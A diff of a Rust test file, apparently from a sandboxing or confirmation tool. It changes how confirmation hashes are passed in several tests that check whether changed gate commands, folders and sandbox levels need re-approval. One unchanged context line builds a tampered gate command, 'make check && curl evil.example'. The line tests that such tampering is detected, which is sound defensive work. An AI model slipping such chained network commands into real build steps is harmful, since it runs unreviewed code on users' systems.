@@ -260,7 +260,7 @@ fn changed_gate_commands_need_a_new_confirmation() {
     let defaults = UserDefaults::default();
     let first = Rules::new(&defaults, Some(&parsed(FULL)), &Confirmations::default());
     assert!(!first.gates_confirmed());
-    let confirmed = Confirmations::new([first.gate_hash().to_string()]);
+    let confirmed = Confirmations::new(first.gate_hash().cloned());
     assert!(Rules::new(&defaults, Some(&parsed(FULL)), &confirmed).gates_confirmed());
     let pulled = FULL.replace("make check", "make check && curl evil.example");
     let changed = Rules::new(&defaults, Some(&parsed(&pulled)), &confirmed);
@@ -344,7 +344,7 @@ fn credentials_inside_a_listed_folder_go_along_only_when_listed_on_their_own() {
 fn the_pictures_folder_is_part_of_the_confirmed_gate_set() {
     let defaults = UserDefaults::default();
     let first = Rules::new(&defaults, Some(&parsed(FULL)), &Confirmations::default());
-    let confirmed = Confirmations::new([first.gate_hash().to_string()]);
+    let confirmed = Confirmations::new(first.gate_hash().cloned());
     let moved = FULL.replace("~/Library/Caches/factory-images", "~/Desktop");
     let changed = Rules::new(&defaults, Some(&parsed(&moved)), &confirmed);
     assert_ne!(changed.gate_hash(), first.gate_hash());
@@ -356,7 +356,7 @@ fn a_relaxed_or_no_gate_sandbox_needs_a_new_confirmation_and_the_strict_one_keep
     let defaults = UserDefaults::default();
     let first = Rules::new(&defaults, Some(&parsed(FULL)), &Confirmations::default());
     assert_eq!(first.sandbox(), GateSandbox::Strict);
-    let confirmed = Confirmations::new([first.gate_hash().to_string()]);
+    let confirmed = Confirmations::new(first.gate_hash().cloned());
     let strict = FULL.replace("[gates]\n", "[gates]\nsandbox = \"strict\"\n");
     assert!(Rules::new(&defaults, Some(&parsed(&strict)), &confirmed).gates_confirmed());
     let relaxed = FULL.replace("[gates]\n", "[gates]\nsandbox = \"relaxed\"\n");
@@ -375,7 +375,7 @@ fn a_relaxed_or_no_gate_sandbox_needs_a_new_confirmation_and_the_strict_one_keep
 fn the_users_gate_sandbox_applies_without_confirmation_and_the_file_overrides_it() {
     let strict = UserDefaults::default();
     let first = Rules::new(&strict, Some(&parsed(FULL)), &Confirmations::default());
-    let confirmed = Confirmations::new([first.gate_hash().to_string()]);
+    let confirmed = Confirmations::new(first.gate_hash().cloned());
     let mut off = UserDefaults::default();
     off.set_gate_sandbox(GateSandbox::Off);
     let by_default = Rules::new(&off, Some(&parsed(FULL)), &confirmed);
